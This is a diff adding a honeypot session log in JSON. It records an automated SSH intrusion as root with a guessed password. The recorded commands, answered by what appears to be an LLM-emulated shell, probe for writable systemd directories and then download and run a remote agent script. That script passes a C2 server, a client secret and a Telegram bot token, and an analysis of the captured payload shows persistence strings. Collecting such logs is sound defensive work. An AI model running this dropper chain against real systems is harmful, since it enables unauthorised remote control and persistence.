@@ -1,5 +1,1701 @@
 [
   {
+    "SessionId": "f9503c6ed8dc4a83",
+    "StartedAt": "2026-12-12T04:18:38.3436685Z",
+    "EndedAt": "2026-12-12T04:18:48.5436161Z",
+    "DurationSeconds": 10.2,
+    "RemoteEndpoint": "104.244.79.113:64082",
+    "RemoteIp": "104.244.79.113",
+    "Username": "root",
+    "ClientVersion": "SSH-2.0-Go",
+    "SshBanner": "SSH-2.0-OpenSSH_7.2p2 Ubuntu",
+    "AuthAccepted": true,
+    "AuthAttempts": [
+      {
+        "Username": "root",
+        "Password": "Admin123.",
+        "AuthMethod": "password",
+        "ConnectionAttemptNumber": 3,
+        "Accepted": true,
+        "AcceptanceReason": "harvest_threshold",
+        "Timestamp": "2026-12-12T04:18:40.1819102Z"
+      }
+    ],
+    "Timeline": [
+      {
+        "Timestamp": "2026-12-12T04:18:38.3436685Z",
+        "Event": "session_start",
+        "Sequence": 1,
+        "Data": {
+          "RemoteEndpoint": "104.244.79.113:64082",
+          "ClientVersion": "pending",
+          "SshBanner": "SSH-2.0-OpenSSH_7.2p2 Ubuntu",
+          "State": "ConnectionAccepted"
+        }
+      },
+      {
+        "Timestamp": "2026-12-12T04:18:40.1819102Z",
+        "Event": "auth_attempt",
+        "Sequence": 2,
+        "Data": {
+          "RemoteEndpoint": "104.244.79.113:64082",
+          "Username": "root",
+          "AuthMethod": "password",
+          "Password": "Admin123.",
+          "ConnectionAttemptNumber": 3,
+          "Accepted": true,
+          "AcceptanceReason": "harvest_threshold"
+        }
+      },
+      {
+        "Timestamp": "2026-12-12T04:18:42.4145505Z",
+        "Event": "shell_session_start",
+        "Sequence": 3,
+        "ChannelId": "4c8f14e7-e306-4c03-a699-9bba4fe616fd",
+        "Data": {
+          "RemoteEndpoint": "104.244.79.113:64082",
+          "Username": "root",
+          "ClientVersion": "SSH-2.0-Go",
+          "SshBanner": "SSH-2.0-OpenSSH_7.2p2 Ubuntu",
+          "State": "ExecOpened",
+          "DurationSeconds": 4.070882,
+          "TimeToCompromiseMs": 4070
+        }
+      },
+      {
+        "Timestamp": "2026-12-12T04:18:42.4339807Z",
+        "Event": "command",
+        "Sequence": 4,
+        "ChannelId": "4c8f14e7-e306-4c03-a699-9bba4fe616fd",
+        "ExchangeId": "f9503c6ed8dc4a83:000001",
+        "Data": {
+          "RemoteEndpoint": "104.244.79.113:64082",
+          "Username": "root",
+          "MessageNumber": 1,
+          "ShellMessageNumber": 1,
+          "Command": "echo $((1\u002B1))",
+          "CommandSequenceLatencyMs": 19,
+          "ActorAutomationHint": "scripted",
+          "DeliveryChannel": "exec",
+          "SemanticComplexity": 4,
+          "MitreAttackTechniques": [
+            "Execution"
+          ]
+        }
+      },
+      {
+        "Timestamp": "2026-12-12T04:18:42.4465805Z",
+        "Event": "command_result",
+        "Sequence": 5,
+        "ChannelId": "4c8f14e7-e306-4c03-a699-9bba4fe616fd",
+        "ExchangeId": "f9503c6ed8dc4a83:000001",
+        "Data": {
+          "RemoteEndpoint": "104.244.79.113:64082",
+          "Username": "root",
+          "MessageNumber": 1,
+          "ShellMessageNumber": 1,
+          "Command": "echo $((1\u002B1))",
+          "Response": "2",
+          "LlmModel": "openai/gpt-6.1-terra",
+          "ResponseSource": "cache",
+          "FailedCommand": false,
+          "ResponseDurationMs": 0,
+          "TuringMultiplier": 0.2
+        }
+      },
+      {
+        "Timestamp": "2026-12-12T04:18:42.4609805Z",
+        "Event": "shell_session_end",
+        "Sequence": 6,
+        "ChannelId": "4c8f14e7-e306-4c03-a699-9bba4fe616fd",
+        "Data": {
+          "RemoteEndpoint": "104.244.79.113:64082",
+          "Username": "root",
+          "ClientVersion": "SSH-2.0-Go",
+          "SshBanner": "SSH-2.0-OpenSSH_7.2p2 Ubuntu",
+          "State": "ExecCompleted",
+          "DurationSeconds": 4.1173124
+        }
+      },
+      {
+        "Timestamp": "2026-12-12T04:18:42.9880635Z",
+        "Event": "shell_session_start",
+        "Sequence": 7,
+        "ChannelId": "c5231103-79f6-4684-85ad-ba88929d0bd7",
+        "Data": {
+          "RemoteEndpoint": "104.244.79.113:64082",
+          "Username": "root",
+          "ClientVersion": "SSH-2.0-Go",
+          "SshBanner": "SSH-2.0-OpenSSH_7.2p2 Ubuntu",
+          "State": "ExecOpened",
+          "DurationSeconds": 4.644395,
+          "TimeToCompromiseMs": 4644
+        }
+      },
+      {
+        "Timestamp": "2026-12-12T04:18:43.0057047Z",
+        "Event": "command",
+        "Sequence": 8,
+        "ChannelId": "c5231103-79f6-4684-85ad-ba88929d0bd7",
+        "ExchangeId": "f9503c6ed8dc4a83:000002",
+        "Data": {
+          "RemoteEndpoint": "104.244.79.113:64082",
+          "Username": "root",
+          "MessageNumber": 2,
+          "ShellMessageNumber": 1,
+          "Command": "set -u\n\nprobe_dir() {\n\tdir=\u0022$1\u0022\n\ttest_file=\u0022$dir/.deploy-write-test.$$\u0022\n\n\tif ! (umask 077 \u0026\u0026 : \u003E \u0022$test_file\u0022) 2\u003E/dev/null; then\n\t\treturn 1\n\tfi\n\n\trm -f \u0022$test_file\u0022 \u003E/dev/null 2\u003E\u00261 || return 1\n\treturn 0\n}\n\nfound=0\n\nfor dir in /etc/systemd/system /etc/init.d; do\n\tif [ -d \u0022$dir\u0022 ]; then\n\t\tfound=1\n\t\tif probe_dir \u0022$dir\u0022; then\n\t\t\techo \u0022WRITABLE:$dir\u0022\n\t\t\texit 0\n\t\tfi\n\t\techo \u0022READ_ONLY:$dir\u0022\n\tfi\ndone\n\nif [ \u0022$found\u0022 -eq 0 ]; then\n\tif [ ! -d /root ]; then\n\t\techo \u0022MISSING:/root\u0022\n\t\texit 1\n\tfi\n\n\tif probe_dir /root; then\n\t\techo \u0022WRITABLE:/root\u0022\n\t\texit 0\n\tfi\n\n\techo \u0022READ_ONLY:/root\u0022\nfi\n\nexit 1",
+          "CommandSequenceLatencyMs": 17,
+          "ActorAutomationHint": "scripted",
+          "DeliveryChannel": "exec",
+          "PersistenceVector": "systemd",
+          "SemanticComplexity": 136,
+          "AssetValuePerceptionScore": 20,
+          "MitreAttackTechniques": [
+            "Execution",
+            "Persistence"
+          ]
+        }
+      },
+      {
+        "Timestamp": "2026-12-12T04:18:45.9488832Z",
+        "Event": "command_result",
+        "Sequence": 9,
+        "ChannelId": "c5231103-79f6-4684-85ad-ba88929d0bd7",
+        "ExchangeId": "f9503c6ed8dc4a83:000002",
+        "Data": {
+          "RemoteEndpoint": "104.244.79.113:64082",
+          "Username": "root",
+          "MessageNumber": 2,
+          "ShellMessageNumber": 1,
+          "Command": "set -u\n\nprobe_dir() {\n\tdir=\u0022$1\u0022\n\ttest_file=\u0022$dir/.deploy-write-test.$$\u0022\n\n\tif ! (umask 077 \u0026\u0026 : \u003E \u0022$test_file\u0022) 2\u003E/dev/null; then\n\t\treturn 1\n\tfi\n\n\trm -f \u0022$test_file\u0022 \u003E/dev/null 2\u003E\u00261 || return 1\n\treturn 0\n}\n\nfound=0\n\nfor dir in /etc/systemd/system /etc/init.d; do\n\tif [ -d \u0022$dir\u0022 ]; then\n\t\tfound=1\n\t\tif probe_dir \u0022$dir\u0022; then\n\t\t\techo \u0022WRITABLE:$dir\u0022\n\t\t\texit 0\n\t\tfi\n\t\techo \u0022READ_ONLY:$dir\u0022\n\tfi\ndone\n\nif [ \u0022$found\u0022 -eq 0 ]; then\n\tif [ ! -d /root ]; then\n\t\techo \u0022MISSING:/root\u0022\n\t\texit 1\n\tfi\n\n\tif probe_dir /root; then\n\t\techo \u0022WRITABLE:/root\u0022\n\t\texit 0\n\tfi\n\n\techo \u0022READ_ONLY:/root\u0022\nfi\n\nexit 1",
+          "Response": "WRITABLE:/etc/systemd/system",
+          "LlmModel": "openai/gpt-6.1-terra",
+          "ResponseSource": "llm",
+          "FailedCommand": false,
+          "ResponseDurationMs": 2942,
+          "PromptTokens": 8004,
+          "CompletionTokens": 24,
+          "TuringMultiplier": 0.59
+        }
+      },
+      {
+        "Timestamp": "2026-12-12T04:18:45.9493621Z",
+        "Event": "shell_session_end",
+        "Sequence": 10,
+        "ChannelId": "c5231103-79f6-4684-85ad-ba88929d0bd7",
+        "Data": {
+          "RemoteEndpoint": "104.244.79.113:64082",
+          "Username": "root",
+          "ClientVersion": "SSH-2.0-Go",
+          "SshBanner": "SSH-2.0-OpenSSH_7.2p2 Ubuntu",
+          "State": "ExecCompleted",
+          "DurationSeconds": 7.6056938
+        }
+      },
+      {
+        "Timestamp": "2026-12-12T04:18:46.6992676Z",
+        "Event": "shell_session_start",
+        "Sequence": 11,
+        "ChannelId": "634f7eca-31af-4778-ac12-ff2af94b5436",
+        "Data": {
+          "RemoteEndpoint": "104.244.79.113:64082",
+          "Username": "root",
+          "ClientVersion": "SSH-2.0-Go",
+          "SshBanner": "SSH-2.0-OpenSSH_7.2p2 Ubuntu",
+          "State": "ExecOpened",
+          "DurationSeconds": 8.3555991,
+          "TimeToCompromiseMs": 8355
+        }
+      },
+      {
+        "Timestamp": "2026-12-12T04:18:46.7185076Z",
+        "Event": "command",
+        "Sequence": 12,
+        "ChannelId": "634f7eca-31af-4778-ac12-ff2af94b5436",
+        "ExchangeId": "f9503c6ed8dc4a83:000003",
+        "Data": {
+          "RemoteEndpoint": "104.244.79.113:64082",
+          "Username": "root",
+          "MessageNumber": 3,
+          "ShellMessageNumber": 1,
+          "Command": "set -u\n\nif command -v nslookup \u003E/dev/null 2\u003E\u00261; then\n\tnslookup raw.githubusercontent.com\n\texit $?\nfi\n\nif command -v dig \u003E/dev/null 2\u003E\u00261; then\n\tdig \u002Btime=5 \u002Btries=1 raw.githubusercontent.com\n\texit $?\nfi\n\nif command -v getent \u003E/dev/null 2\u003E\u00261; then\n\tgetent ahosts raw.githubusercontent.com\n\texit $?\nfi\n\necho \u0022NO_DNS_LOOKUP_TOOL\u0022 \u003E\u00262\nexit 127",
+          "CommandSequenceLatencyMs": 19,
+          "ActorAutomationHint": "scripted",
+          "DeliveryChannel": "exec",
+          "SemanticComplexity": 66,
+          "MitreAttackTechniques": [
+            "Execution"
+          ]
+        }
+      },
+      {
+        "Timestamp": "2026-12-12T04:18:46.7336892Z",
+        "Event": "command_result",
+        "Sequence": 13,
+        "ChannelId": "634f7eca-31af-4778-ac12-ff2af94b5436",
+        "ExchangeId": "f9503c6ed8dc4a83:000003",
+        "Data": {
+          "RemoteEndpoint": "104.244.79.113:64082",
+          "Username": "root",
+          "MessageNumber": 3,
+          "ShellMessageNumber": 1,
+          "Command": "set -u\n\nif command -v nslookup \u003E/dev/null 2\u003E\u00261; then\n\tnslookup raw.githubusercontent.com\n\texit $?\nfi\n\nif command -v dig \u003E/dev/null 2\u003E\u00261; then\n\tdig \u002Btime=5 \u002Btries=1 raw.githubusercontent.com\n\texit $?\nfi\n\nif command -v getent \u003E/dev/null 2\u003E\u00261; then\n\tgetent ahosts raw.githubusercontent.com\n\texit $?\nfi\n\necho \u0022NO_DNS_LOOKUP_TOOL\u0022 \u003E\u00262\nexit 127",
+          "Response": "Server:\t\t10.0.0.1\r\nAddress:\t10.0.0.1#53\r\n\r\nNon-authoritative answer:\r\nName:\traw.githubusercontent.com\r\nAddress: 185.199.108.133\r\nName:\traw.githubusercontent.com\r\nAddress: 185.199.109.133\r\nName:\traw.githubusercontent.com\r\nAddress: 185.199.110.133\r\nName:\traw.githubusercontent.com\r\nAddress: 185.199.111.133",
+          "LlmModel": "openai/gpt-6.1-terra",
+          "ResponseSource": "cache",
+          "FailedCommand": false,
+          "ResponseDurationMs": 0,
+          "TuringMultiplier": 0.2
+        }
+      },
+      {
+        "Timestamp": "2026-12-12T04:18:46.7557916Z",
+        "Event": "shell_session_end",
+        "Sequence": 14,
+        "ChannelId": "634f7eca-31af-4778-ac12-ff2af94b5436",
+        "Data": {
+          "RemoteEndpoint": "104.244.79.113:64082",
+          "Username": "root",
+          "ClientVersion": "SSH-2.0-Go",
+          "SshBanner": "SSH-2.0-OpenSSH_7.2p2 Ubuntu",
+          "State": "ExecCompleted",
+          "DurationSeconds": 8.4121235
+        }
+      },
+      {
+        "Timestamp": "2026-12-12T04:18:47.4735572Z",
+        "Event": "shell_session_start",
+        "Sequence": 15,
+        "ChannelId": "6b1e173a-2bc7-44ec-8cad-03f532899e80",
+        "Data": {
+          "RemoteEndpoint": "104.244.79.113:64082",
+          "Username": "root",
+          "ClientVersion": "SSH-2.0-Go",
+          "SshBanner": "SSH-2.0-OpenSSH_7.2p2 Ubuntu",
+          "State": "ExecOpened",
+          "DurationSeconds": 9.1298887,
+          "TimeToCompromiseMs": 9129
+        }
+      },
+      {
+        "Timestamp": "2026-12-12T04:18:47.4864801Z",
+        "Event": "command",
+        "Sequence": 16,
+        "ChannelId": "6b1e173a-2bc7-44ec-8cad-03f532899e80",
+        "ExchangeId": "f9503c6ed8dc4a83:000004",
+        "Data": {
+          "RemoteEndpoint": "104.244.79.113:64082",
+          "Username": "root",
+          "MessageNumber": 4,
+          "ShellMessageNumber": 1,
+          "Command": "command -v wget \u003E/dev/null 2\u003E\u00261 \u0026\u0026 echo OK || echo MISSING",
+          "CommandSequenceLatencyMs": 12,
+          "ActorAutomationHint": "scripted",
+          "DeliveryChannel": "exec",
+          "SemanticComplexity": 21,
+          "MitreAttackTechniques": [
+            "Execution"
+          ]
+        }
+      },
+      {
+        "Timestamp": "2026-12-12T04:18:47.5013162Z",
+        "Event": "command_result",
+        "Sequence": 17,
+        "ChannelId": "6b1e173a-2bc7-44ec-8cad-03f532899e80",
+        "ExchangeId": "f9503c6ed8dc4a83:000004",
+        "Data": {
+          "RemoteEndpoint": "104.244.79.113:64082",
+          "Username": "root",
+          "MessageNumber": 4,
+          "ShellMessageNumber": 1,
+          "Command": "command -v wget \u003E/dev/null 2\u003E\u00261 \u0026\u0026 echo OK || echo MISSING",
+          "Response": "OK",
+          "LlmModel": "openai/gpt-6.1-terra",
+          "ResponseSource": "cache",
+          "FailedCommand": false,
+          "ResponseDurationMs": 0,
+          "TuringMultiplier": 0.2
+        }
+      },
+      {
+        "Timestamp": "2026-12-12T04:18:47.5119295Z",
+        "Event": "shell_session_end",
+        "Sequence": 18,
+        "ChannelId": "6b1e173a-2bc7-44ec-8cad-03f532899e80",
+        "Data": {
+          "RemoteEndpoint": "104.244.79.113:64082",
+          "Username": "root",
+          "ClientVersion": "SSH-2.0-Go",
+          "SshBanner": "SSH-2.0-OpenSSH_7.2p2 Ubuntu",
+          "State": "ExecCompleted",
+          "DurationSeconds": 9.1682614
+        }
+      },
+      {
+        "Timestamp": "2026-12-12T04:18:48.1185087Z",
+        "Event": "shell_session_start",
+        "Sequence": 19,
+        "ChannelId": "48e15238-9e92-469b-a3d5-1a391f1d31fb",
+        "Data": {
+          "RemoteEndpoint": "104.244.79.113:64082",
+          "Username": "root",
+          "ClientVersion": "SSH-2.0-Go",
+          "SshBanner": "SSH-2.0-OpenSSH_7.2p2 Ubuntu",
+          "State": "ExecOpened",
+          "DurationSeconds": 9.7748402,
+          "TimeToCompromiseMs": 9774
+        }
+      },
+      {
+        "Timestamp": "2026-12-12T04:18:48.1383271Z",
+        "Event": "command",
+        "Sequence": 20,
+        "ChannelId": "48e15238-9e92-469b-a3d5-1a391f1d31fb",
+        "ExchangeId": "f9503c6ed8dc4a83:000005",
+        "Data": {
+          "RemoteEndpoint": "104.244.79.113:64082",
+          "Username": "root",
+          "MessageNumber": 5,
+          "ShellMessageNumber": 1,
+          "Command": "wget --no-check-certificate -O agent.sh https://raw.githubusercontent.com/nezha-rs/agent-rust/main/agent2.sh \u0026\u0026 chmod \u002Bx agent.sh \u0026\u0026 env NZ_SERVER=\u0027dash-server.132546.xyz:8007\u0027 NZ_TLS=false NZ_CLIENT_SECRET=\u0027LluIEPW4YELMU0q73fVmuGftFqao4C3j\u0027 TG_BOT_TOKEN=\u00278852603513:AAFNtQq38ZwzTRl4s2OuqV4JgxbzTtYLNtQ\u0027 TG_CHAT_ID=\u0027-1004362596133\u0027 ./agent.sh --download-base http://sock-server.132546.xyz/nezha/v2.1.0",
+          "CommandSequenceLatencyMs": 19,
+          "ActorAutomationHint": "scripted",
+          "DeliveryChannel": "exec",
+          "DiscoveryDepthScore": 8,
+          "PayloadUrls": [
+            "https://raw.githubusercontent.com/nezha-rs/agent-rust/main/agent2.sh",
+            "http://sock-server.132546.xyz/nezha/v2.1.0"
+          ],
+          "EgressTargets": [
+            "--no-check-certificate"
+          ],
+          "SemanticComplexity": 27,
+          "AssetValuePerceptionScore": 92,
+          "MitreAttackTechniques": [
+            "Execution",
+            "Command and Control",
+            "Discovery"
+          ]
+        }
+      },
+      {
+        "Timestamp": "2026-12-12T04:18:48.1388086Z",
+        "Event": "payload_capture",
+        "Sequence": 24,
+        "ChannelId": "48e15238-9e92-469b-a3d5-1a391f1d31fb",
+        "ExchangeId": "f9503c6ed8dc4a83:000005",
+        "Data": {
+          "RemoteEndpoint": "104.244.79.113:64082",
+          "Url": "https://raw.githubusercontent.com/nezha-rs/agent-rust/main/agent2.sh",
+          "Status": "captured",
+          "HttpStatusCode": 200,
+          "BytesCaptured": 120406,
+          "Sha256": "88024f63821ddad4e004f237ad3b0960c3b930a7031a542e79bf0c7d79aead42",
+          "Path": "/var/log/funnypot/uploads/f9503c6e/20261212041848_agent2.sh.quarantine",
+          "MetadataPath": "/var/log/funnypot/uploads/f9503c6e/20261212041848_agent2.sh.quarantine.meta.json",
+          "Analysis": {
+            "FileFormat": "Script (#!/usr/bin/env sh)",
+            "Summary": "Script (#!/usr/bin/env sh) | entropy 5.18 | indicators: shell-execution:/bin/sh, persistence:crontab, persistence:systemd, dropper:wget",
+            "MimeType": "text/x-shellscript",
+            "Shebang": "#!/usr/bin/env sh",
+            "Entropy": 5.175,
+            "IsExecutable": true,
+            "IsLikelyPackedOrEncrypted": false,
+            "MagicBytesHex": "23212f7573722f62696e2f656e762073",
+            "NotableStrings": [
+              "if ! has_cmd curl \u0026\u0026 ! has_cmd wget \u0026\u0026 ! has_cmd uclient-fetch \u0026\u0026 ! busybox_has_applet wget; then",
+              "for elf_file in /bin/busybox /bin/sh /usr/bin/env; do",
+              "\u0022$BUSYBOX_PATH\u0022 wget -T \u0022$NZ_RUNTIME_DOWNLOAD_TIMEOUT\u0022 --no-check-certificate -O \u0022$destination\u0022 \u0022$url\u0022 \u003E\u003E \u0022$download_log\u0022 2\u003E\u00261 \u0026\u0026 { rm -f \u0022$download_log\u0022; return 0; }",
+              "\u0022$BUSYBOX_PATH\u0022 wget -T \u0022$NZ_RUNTIME_DOWNLOAD_TIMEOUT\u0022 -O \u0022$destination\u0022 \u0022$url\u0022 \u003E\u003E \u0022$download_log\u0022 2\u003E\u00261 \u0026\u0026 { rm -f \u0022$download_log\u0022; return 0; }",
+              "\u0022$BUSYBOX_PATH\u0022 wget -T \u0022$NZ_DOWNLOAD_TIMEOUT\u0022 --no-check-certificate -O \u0022$destination\u0022 \u0022$url\u0022 \u003E\u003E \u0022$LOG_FILE\u0022 2\u003E\u00261 \u0026\u0026 return 0",
+              "if auto_insecure_tls \u0022$download_log\u0022 \u0026\u0026 \u0022$BUSYBOX_PATH\u0022 wget --help 2\u003E\u00261 | grep -q -- \u0027--no-check-certificate\u0027; then",
+              "append_log \u0022WARN: certificate verification failed; retrying BusyBox wget without certificate verification\u0022",
+              "\u0022$BUSYBOX_PATH\u0022 wget -T \u0022$NZ_DOWNLOAD_TIMEOUT\u0022 -O \u0022$destination\u0022 \u0022$url\u0022 \u003E\u003E \u0022$LOG_FILE\u0022 2\u003E\u00261 \u0026\u0026 return 0",
+              "if auto_insecure_tls \u0026\u0026 \u0022$BUSYBOX_PATH\u0022 wget --help 2\u003E\u00261 | grep -q -- \u0027--no-check-certificate\u0027; then",
+              "echo \u0027certificate verification failed; retrying BusyBox wget without certificate verification\u0027 \u003E\u00262",
+              "if busybox_has_applet wget \u0026\u0026 \u0022$BUSYBOX_PATH\u0022 wget --help 2\u003E\u00261 | grep -q -- \u0027--post-data\u0027; then",
+              "die \u0022Downloading requires curl, wget, uclient-fetch or BusyBox wget with HTTPS support.\u0022",
+              "[ \u0022$found\u0022 -ne 0 ] || echo \u0027curl, wget, uclient-fetch, or BusyBox wget is required\u0027 \u003E\u00262",
+              "if \u0022$BUSYBOX_PATH\u0022 wget -qO- --post-data=\u0022$post_data\u0022 \u0022$api_url\u0022 \u003E/dev/null 2\u003E\u00261; then",
+              "printf \u0027%s\\n\u0027 \u0027#!/bin/sh\u0027 \u0027### BEGIN INIT INFO\u0027 \u0027# Provides: nezha-agent\u0027 \u0027# Required-Start: $network\u0027 \u0027# Required-Stop: $network\u0027 \u0027# Default-Start: 2 3 4 5\u0027 \u0027# Default-Stop: 0 1 6\u0027 \u0027# Short-D",
+              "elif has_cmd systemctl \u0026\u0026 [ -d /etc/systemd/system ] \u0026\u0026 [ -d /run/systemd/system ]; then",
+              "Command debug mode executes the trusted command through /bin/sh -c, sends its",
+              "for boot_hook in \u0022$NZ_BUSYBOX_RCS_PATH\u0022 /etc/init.d/rcS /etc/rcS; do",
+              "/bin/busybox /sbin/busybox /usr/bin/busybox /usr/sbin/busybox; do",
+              "printf \u0027#!/bin/sh %s\\n\\n\u0027 \u0022$NZ_OPENWRT_RC_COMMON\u0022",
+              "printf \u0027%s\\n\u0027 \u0027#!/bin/sh\u0027 \u0027\u0027 \u0027set -eu\u0027",
+              "NZ_RELEASE_BASE=\u0022${NZ_RELEASE_BASE:-https://github.com/${NZ_RELEASE_REPOSITORY}/releases/download/${NZ_RELEASE_TAG}}\u0022",
+              "env NZ_SERVER=host:port NZ_CLIENT_SECRET=secret sh agent2.sh --download-base http://mirror.example/nezha/v2.1.0",
+              "api_url=\u0022https://api.telegram.org/bot${TG_BOT_TOKEN}/sendMessage\u0022",
+              "http://?*|https://?*) ;;",
+              "for compat_applet in awk sed grep cut tr head tail wc df mktemp mkdir rmdir cp mv rm chmod chown cat env od hexdump dd getconf uname id find hostname date sleep kill ps nohup stat sha256sum md5sum",
+              "[ -z \u0022$missing_tools\u0022 ] || die \u0022Missing required tools:$missing_tools. Native tools or matching BusyBox applets are required; NZ_BUSYBOX_PATH can specify BusyBox.\u0022",
+              "wget -T \u0022$NZ_RUNTIME_DOWNLOAD_TIMEOUT\u0022 --no-check-certificate -O \u0022$destination\u0022 \u0022$url\u0022 \u003E\u003E \u0022$download_log\u0022 2\u003E\u00261 \u0026\u0026 { rm -f \u0022$download_log\u0022; return 0; }",
+              "wget -T \u0022$NZ_RUNTIME_DOWNLOAD_TIMEOUT\u0022 -O \u0022$destination\u0022 \u0022$url\u0022 \u003E\u003E \u0022$download_log\u0022 2\u003E\u00261 \u0026\u0026 { rm -f \u0022$download_log\u0022; return 0; }",
+              "compatibility_env LC_ALL=C crontab -l \u003E \u0022$cron_temp\u0022 2\u003E \u0022${cron_temp}.error\u0022 \u0026\u0026 cron_status=0 || cron_status=$?",
+              "wget -T \u0022$NZ_DOWNLOAD_TIMEOUT\u0022 --no-check-certificate -O \u0022$destination\u0022 \u0022$url\u0022 \u003E\u003E \u0022$LOG_FILE\u0022 2\u003E\u00261 \u0026\u0026 return 0",
+              "require_tools awk sed grep cut tr head tail wc df mktemp mkdir rmdir cp mv rm chmod chown cat env uname id sh"
+            ],
+            "ExtractedUrls": [
+              "https://github.com/$",
+              "http://mirror.example/nezha/v2.1.0",
+              "https://api.telegram.org/bot$",
+              "http://?*",
+              "https://?*"
+            ],
+            "ExtractedIpAddresses": [],
+            "SuspiciousIndicators": [
+              "shell-execution:/bin/sh",
+              "persistence:crontab",
+              "persistence:systemd",
+              "dropper:wget",
+              "dropper:curl",
+              "tooling:busybox",
+              "staging:chmod"
+            ]
+          }
+        }
+      },
+      {
+        "Timestamp": "2026-12-12T04:18:48.1388189Z",
+        "Event": "payload_capture",
+        "Sequence": 25,
+        "ChannelId": "48e15238-9e92-469b-a3d5-1a391f1d31fb",
+        "ExchangeId": "f9503c6ed8dc4a83:000005",
+        "Data": {
+          "RemoteEndpoint": "104.244.79.113:64082",
+          "Url": "http://sock-server.132546.xyz/nezha/v2.1.0",
+          "Status": "captured",
+          "HttpStatusCode": 200,
+          "BytesCaptured": 6573,
+          "Sha256": "9de687838d361b1226c9d61fcdde2df4deb7f46987c8e92eacc428c80c26d604",
+          "Path": "/var/log/funnypot/uploads/f9503c6e/20261212041848_v2.1.0.quarantine",
+          "MetadataPath": "/var/log/funnypot/uploads/f9503c6e/20261212041848_v2.1.0.quarantine.meta.json",
+          "Analysis": {
+            "FileFormat": "UTF-8/ASCII text",
+            "Summary": "UTF-8/ASCII text | entropy 5.05",
+            "MimeType": "text/plain",
+            "Entropy": 5.046,
+            "IsExecutable": false,
+            "IsLikelyPackedOrEncrypted": false,
+            "MagicBytesHex": "3c68746d6c3e0d0a3c686561643e3c74",
+            "NotableStrings": [
+              "\u003Ca href=\u0022UPX-nezha-agent-rust-v2.1.0-linux-armv7-cortex-a9-softfloat-no-vfp-static-elf\u0022\u003EUPX-nezha-agent-rust-v2.1.0-linux-armv7-cortex-..\u0026gt;\u003C/a\u003E 02-Dec-2026 15:40      1M",
+              "\u003Ca href=\u0022nezha-agent-rust-v2.1.0-linux-armv7-cortex-a9-softfloat-no-vfp-static-elf\u0022\u003Enezha-agent-rust-v2.1.0-linux-armv7-cortex-a9-s..\u0026gt;\u003C/a\u003E 02-Dec-2026 15:40      3M",
+              "\u003Ca href=\u0022nezha-agent-rust-v2.1.0-openbsd-armv5te-eabi5-experimental-static-elf\u0022\u003Enezha-agent-rust-v2.1.0-openbsd-armv5te-eabi5-e..\u0026gt;\u003C/a\u003E 02-Dec-2026 15:40      3M",
+              "\u003Ca href=\u0022nezha-agent-rust-v2.1.0-openbsd-armv6-eabi5-experimental-static-elf\u0022\u003Enezha-agent-rust-v2.1.0-openbsd-armv6-eabi5-exp..\u0026gt;\u003C/a\u003E 02-Dec-2026 15:40      3M",
+              "\u003Ca href=\u0022UPX-nezha-agent-rust-v2.1.0-linux-mips32-be-hardfloat-static-elf\u0022\u003EUPX-nezha-agent-rust-v2.1.0-linux-mips32-be-har..\u0026gt;\u003C/a\u003E 02-Dec-2026 15:40      1M",
+              "\u003Ca href=\u0022UPX-nezha-agent-rust-v2.1.0-linux-mips32-be-softfloat-static-elf\u0022\u003EUPX-nezha-agent-rust-v2.1.0-linux-mips32-be-sof..\u0026gt;\u003C/a\u003E 02-Dec-2026 15:40      1M",
+              "\u003Ca href=\u0022UPX-nezha-agent-rust-v2.1.0-linux-mips32-le-hardfloat-static-elf\u0022\u003EUPX-nezha-agent-rust-v2.1.0-linux-mips32-le-har..\u0026gt;\u003C/a\u003E 02-Dec-2026 15:40      1M",
+              "\u003Ca href=\u0022UPX-nezha-agent-rust-v2.1.0-linux-mips32-le-softfloat-static-elf\u0022\u003EUPX-nezha-agent-rust-v2.1.0-linux-mips32-le-sof..\u0026gt;\u003C/a\u003E 02-Dec-2026 15:40      1M",
+              "\u003Ca href=\u0022UPX-nezha-agent-rust-v2.1.0-linux-armv5te-softfloat-static-elf\u0022\u003EUPX-nezha-agent-rust-v2.1.0-linux-armv5te-softf..\u0026gt;\u003C/a\u003E 02-Dec-2026 15:40      1M",
+              "\u003Ca href=\u0022UPX-nezha-agent-rust-v2.1.0-linux-armv6-softfloat-static-elf\u0022\u003EUPX-nezha-agent-rust-v2.1.0-linux-armv6-softflo..\u0026gt;\u003C/a\u003E 02-Dec-2026 15:40      1M",
+              "\u003Ca href=\u0022UPX-nezha-agent-rust-v2.1.0-linux-armv7-hardfloat-static-elf\u0022\u003EUPX-nezha-agent-rust-v2.1.0-linux-armv7-hardflo..\u0026gt;\u003C/a\u003E 02-Dec-2026 15:40      1M",
+              "\u003Ca href=\u0022nezha-agent-rust-v2.1.0-linux-mips32-be-hardfloat-static-elf\u0022\u003Enezha-agent-rust-v2.1.0-linux-mips32-be-hardflo..\u0026gt;\u003C/a\u003E 02-Dec-2026 15:40      5M",
+              "\u003Ca href=\u0022nezha-agent-rust-v2.1.0-linux-mips32-be-softfloat-static-elf\u0022\u003Enezha-agent-rust-v2.1.0-linux-mips32-be-softflo..\u0026gt;\u003C/a\u003E 02-Dec-2026 15:40      5M",
+              "\u003Ca href=\u0022nezha-agent-rust-v2.1.0-linux-mips32-le-hardfloat-static-elf\u0022\u003Enezha-agent-rust-v2.1.0-linux-mips32-le-hardflo..\u0026gt;\u003C/a\u003E 02-Dec-2026 15:40      5M",
+              "\u003Ca href=\u0022nezha-agent-rust-v2.1.0-linux-mips32-le-softfloat-static-elf\u0022\u003Enezha-agent-rust-v2.1.0-linux-mips32-le-softflo..\u0026gt;\u003C/a\u003E 02-Dec-2026 15:40      5M",
+              "\u003Ca href=\u0022nezha-agent-rust-v2.1.0-linux-mips64-be-hardfloat-static-elf\u0022\u003Enezha-agent-rust-v2.1.0-linux-mips64-be-hardflo..\u0026gt;\u003C/a\u003E 02-Dec-2026 15:40      5M",
+              "\u003Ca href=\u0022nezha-agent-rust-v2.1.0-linux-mips64-be-softfloat-static-elf\u0022\u003Enezha-agent-rust-v2.1.0-linux-mips64-be-softflo..\u0026gt;\u003C/a\u003E 02-Dec-2026 15:40      5M",
+              "\u003Ca href=\u0022nezha-agent-rust-v2.1.0-linux-mips64-le-hardfloat-static-elf\u0022\u003Enezha-agent-rust-v2.1.0-linux-mips64-le-hardflo..\u0026gt;\u003C/a\u003E 02-Dec-2026 15:40      5M",
+              "\u003Ca href=\u0022nezha-agent-rust-v2.1.0-linux-mips64-le-softfloat-static-elf\u0022\u003Enezha-agent-rust-v2.1.0-linux-mips64-le-softflo..\u0026gt;\u003C/a\u003E 02-Dec-2026 15:40      5M",
